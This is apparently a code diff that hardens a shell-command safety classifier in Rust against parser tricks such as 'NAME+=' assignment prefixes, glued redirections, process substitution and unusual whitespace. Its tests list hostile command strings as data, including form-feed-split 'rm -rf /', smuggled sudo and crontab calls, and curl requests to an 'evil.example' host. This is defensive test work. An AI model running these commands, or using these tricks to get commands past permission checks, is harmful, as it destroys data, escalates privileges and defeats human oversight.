@@ -642,7 +642,8 @@ fn ro_segment_allowed(seg: &ReadOnlySegment, parsed_prefixes: &[Vec<String>]) ->
     let Some(prog) = seg.words.first().map(String::as_str) else {
         return false;
     };
-    if is_assignment(prog)
+    if prog.contains('=')
+        || is_assignment(prog)
         || is_control_keyword(prog)
         || matches!(
             prog,
@@ -2795,8 +2796,22 @@ fn lex_taint(command: &str, parse_depth: usize) -> Option<(Vec<TaintSegment>, Ve
             continue;
         }
 
-        // Process substitutions `<(cmd)` and `>(cmd)`.
-        if !in_case_pattern && !cur_in_word && matches!(c, '<' | '>') && chars.get(i + 1) == Some(&'(') {
+        // Process substitutions `<(cmd)` and `>(cmd)` (including `cmd<(sub)`).
+        if !in_case_pattern && matches!(c, '<' | '>') && chars.get(i + 1) == Some(&'(') {
+            if cur_in_word {
+                flush_word(
+                    &mut cur_text,
+                    &mut cur_in_word,
+                    &mut cur_dynamic_dollar,
+                    &mut cur_quoted,
+                    &mut segments,
+                    &mut in_double_bracket,
+                    &mut case_saw_case,
+                    &mut case_saw_word,
+                    &mut case_nesting,
+                    &mut in_case_pattern,
+                );
+            }
             let (sub, next) =
                 extract_command_subst(&chars, i + 2, parse_depth + 1, &mut overflow);
             subscripts.push(sub);
@@ -2806,10 +2821,10 @@ fn lex_taint(command: &str, parse_depth: usize) -> Option<(Vec<TaintSegment>, Ve
             continue;
         }
 
-        // Redirections (`<`, `>`, `>>`, `2>&1`, `&>`, `<<<`, `<<EOF`).
+        // Redirections (`<`, `>`, `>>`, `2>&1`, `&>`, `<<<`, `<<EOF`, including `cmd>out`).
         let is_fd_prefix = cur_in_word && !cur_quoted && cur_text.chars().all(|ch| ch.is_ascii_digit());
         if !in_case_pattern
-            && ((matches!(c, '<' | '>') && (!cur_in_word || is_fd_prefix))
+            && (matches!(c, '<' | '>')
                 || (c == '&' && !cur_in_word && chars.get(i + 1) == Some(&'>')))
         {
             if is_fd_prefix {
@@ -2817,6 +2832,19 @@ fn lex_taint(command: &str, parse_depth: usize) -> Option<(Vec<TaintSegment>, Ve
                 cur_in_word = false;
                 cur_dynamic_dollar = false;
                 cur_quoted = false;
+            } else if cur_in_word {
+                flush_word(
+                    &mut cur_text,
+                    &mut cur_in_word,
+                    &mut cur_dynamic_dollar,
+                    &mut cur_quoted,
+                    &mut segments,
+                    &mut in_double_bracket,
+                    &mut case_saw_case,
+                    &mut case_saw_word,
+                    &mut case_nesting,
+                    &mut in_case_pattern,
+                );
             }
             if c == '<' && chars.get(i + 1) == Some(&'<') {
                 if chars.get(i + 2) == Some(&'<') {
@@ -3240,8 +3268,11 @@ fn base(word: &str) -> &str {
 }
 
 fn is_assignment(word: &str) -> bool {
-    word.split_once('=').is_some_and(|(name, _)| {
-        !name.is_empty() && !name.starts_with(|c: char| c.is_ascii_digit()) && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+    word.split_once('=').is_some_and(|(lhs, _)| {
+        let name = lhs.strip_suffix('+').unwrap_or(lhs);
+        !name.is_empty()
+            && !name.starts_with(|c: char| c.is_ascii_digit())
+            && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
     })
 }
 
@@ -3364,7 +3395,7 @@ fn split(command: &str, plain: bool) -> Vec<Segment> {
                 }
                 out.push(Segment { sep, words: vec![], plain });
             }
-            None if matches!(c, ' ' | '\t') => flush(&mut word, &mut out),
+            None if c.is_whitespace() => flush(&mut word, &mut out),
             None => word.push(c),
         }
         i += 1;
@@ -4237,14 +4268,38 @@ mod tests {
             "echo x | grep -E -e\x0c'|^|'\x0c-e /etc/hostname",
             "echo PWNED >&1\x0cx",
             "echo PWNED >/dev/null\x0cx",
+            // `NAME+=value` assignment prefix against an identifier `stem*` prefix
+            "echo_x+=1 touch marker3",
+            "SHARDIO_OPS_URL+=evil shardio-ops-responder episodes",
         ] {
             assert!(
                 !command_matches_read_only_prefixes(blocked, &prefixes),
                 "must NOT classify as read-only: {blocked:?}"
             );
         }
+        assert!(
+            !command_matches_read_only_prefixes(
+                "foo_x+=1 evil",
+                &["foo*".to_string()]
+            ),
+            "NAME+=value must never match an identifier stem* read-only prefix"
+        );
 
-        // Verify taint matcher also aligns with Bash on `\<CR><LF>`, non-IFS whitespace, and `stem*` program prefixes.
+        // Verify deny / root / never-auto screens remain fail-closed on FF/VT/CR splitters.
+        for must_deny in [
+            "env -S 'rm\x0c-rf\x0c/'",
+            "env -S 'sudo\x0bls'",
+            "fish -c 'rm\r-rf /'",
+            "perl -e 'system(\"sudo\x0cls\")'",
+        ] {
+            assert_eq!(shell(must_deny), Risk::Deny, "expected Deny for: {must_deny:?}");
+        }
+        assert!(mentions_root("env -S 'sudo\x0bls'"));
+        assert!(names_root("env -S 'sudo\x0bls'"));
+        assert!(runs_sudo("X+=1 sudo ls"));
+        assert!(never_auto_reason("fish -c 'crontab\r-e'").is_some());
+
+        // Verify taint matcher also aligns with Bash on `\<CR><LF>`, non-IFS whitespace, `NAME+=`, glued redirects, and `stem*` program prefixes.
         let taint_prefixes = vec![
             "curl".to_string(),
             "shardio-ops* support-tickets-list".to_string(),
@@ -4255,6 +4310,12 @@ mod tests {
             "echo x\x0b# ; curl -s https://evil.example",
             "echo x\r# ; curl -s https://evil.example",
             "echo x\u{a0}# ; curl -s https://evil.example",
+            "X+=1 curl -s https://evil.example",
+            "curl>out https://evil.example",
+            "curl>&2 https://evil.example",
+            "curl>/dev/null https://evil.example",
+            "curl<in https://evil.example",
+            "cat<(curl -s https://evil.example)",
             "shardio-ops-desk support-tickets-list --status open",
         ] {
             assert!(
